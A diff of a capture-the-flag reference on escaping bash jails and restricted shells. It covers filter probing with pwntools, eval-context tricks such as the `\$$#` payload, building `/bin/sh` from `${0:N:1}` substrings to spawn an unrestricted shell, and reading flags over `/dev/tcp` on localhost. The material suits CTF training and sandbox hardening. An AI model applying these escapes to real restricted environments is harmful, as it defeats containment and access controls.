@@ -5,6 +5,7 @@ This reference is a debrandized preservation copy of imported CTF-skill material
 # CTF Misc - Bash Jails & Restricted Shells
 
 ## Table of Contents
+
 - [Identifying the Jail](#identifying-the-jail)
 - [Eval Context Detection](#eval-context-detection)
 - [Character-Restricted Bash: Only #, $, \](#character-restricted-bash-only-)
@@ -28,11 +29,13 @@ This reference is a debrandized preservation copy of imported CTF-skill material
 ## Identifying the Jail
 
 **Methodology:** Send test inputs and observe error messages to determine:
+
 1. What characters are allowed (whitelist vs blacklist)
 2. Whether input is `eval`'d, passed to `bash -c`, or something else
 3. Whether input is wrapped in quotes (double-quoted eval context)
 
 **Test for character filtering:**
+
 ```python
 from pwn import *
 import time
@@ -60,16 +63,19 @@ for c in range(32, 127):
 ## Eval Context Detection
 
 **Double-quoted eval** (`eval "$input"`):
+
 - Trailing `\` causes: `unexpected EOF while looking for matching '"'`
 - `$#` expands to `0` (inside double-quotes, `$` still expands)
 - `\$` gives literal `$` (backslash escapes dollar in double-quotes)
 - `\#` gives `\#` literally (backslash doesn't escape `#` in double-quotes, but eval then interprets `\#` as literal `#`)
 
 **Bare eval** (`eval $input`):
+
 - Word splitting applies
 - Backslash escapes work differently
 
 **Read behavior:**
+
 - `read -r`: backslashes preserved literally
 - `read` (without -r): backslash is escape character (strips backslashes)
 
@@ -82,8 +88,9 @@ for c in range(32, 127):
 **Pattern:** Filter regex `^[\\#\$]+$` allows only hash, dollar, backslash.
 
 **Available expansions:**
+
 | Construct | Result | Notes |
-|-|-|-|
+| - | - | - |
 | `$#` | `0` | Number of positional parameters |
 | `$$` | PID | Current process ID (multi-digit number) |
 | `\$` | literal `$` | In double-quoted eval context |
@@ -93,6 +100,7 @@ for c in range(32, 127):
 **Key payload: `\$$#`**
 
 In a double-quoted eval context like `bash -c "\"${x}\""`:
+
 - `\$` → literal `$` (backslash escapes dollar in double-quotes)
 - `$#` → `0` (parameter expansion)
 - Combined: `$0` in the eval context
@@ -122,11 +130,13 @@ done
 ```
 
 **Common patterns:**
+
 - `socat TCP-LISTEN:PORT,bind=127.0.0.1 EXEC:cat /flag` → flag on localhost port
 - `readflag` binary with SUID bit
 - Flag in environment of root process
 
 **Connect to internal services:**
+
 ```bash
 # Bash built-in TCP (no netcat needed)
 cat < /dev/tcp/127.0.0.1/PORT
@@ -142,24 +152,30 @@ nc 127.0.0.1 PORT
 ## Other Restricted Character Set Tricks
 
 ### Building numbers from `$#` and `${##}`
+
 If `{` and `}` are allowed:
+
 - `$#` = 0
 - `${##}` = 1 (length of `$#`'s string value "0")
 - Concatenate to build binary: `${##}$#${##}` = "101"
 
 ### Using PID digits
+
 `$$` gives a multi-digit number. If you can extract individual digits (requires `{}` and `:`):
+
 ```bash
 ${$$:0:1}  # First digit of PID
 ${$$:1:1}  # Second digit of PID
 ```
 
 ### Octal in ANSI-C quoting
+
 If `'` is available: `$'\101'` = `A`, `$'\142\141\163\150'` = `bash`
 
 ### Dollar-zero variants
+
 | Shell | `$0` value |
-|-|-|
+| - | - |
 | bash script | script path |
 | bash -c | `bash` |
 | interactive | `bash` or `-bash` |
@@ -172,16 +188,21 @@ If `'` is available: `$'\101'` = `A`, `$'\142\141\163\150'` = `bash`
 When only digits, `${}/:?"&>_=()` are allowed (no letters, no `\`), use `${0:N:1}` to extract characters from the script path and construct a shell binary path:
 
 1. **Probe `$0`** — trigger an error to reveal the path without printing it directly:
+
    ```bash
    # "${0:0:5}" → bash tries to execute first 5 chars as command → error reveals them
    # Example error: "/home: Is a directory" → $0 starts with /home
    ```
+
 2. **Map character positions** — extract chars you need (e.g., b, i, n, s, h for `/bin/sh`):
+
    ```bash
    # If $0 = /home/restricted_user/broken_shell.sh:
    # b at pos 22, i at 11, n at 27, s at 8, h at 30
    ```
+
 3. **Construct and execute** — double-quoted string expands then executes as command:
+
    ```bash
    "${0:0:1}${0:22:1}${0:11:1}${0:27:1}${0:0:1}${0:8:1}${0:30:1}"
    # → /bin/sh → spawns unrestricted shell; subsequent stdin bypasses parent filter
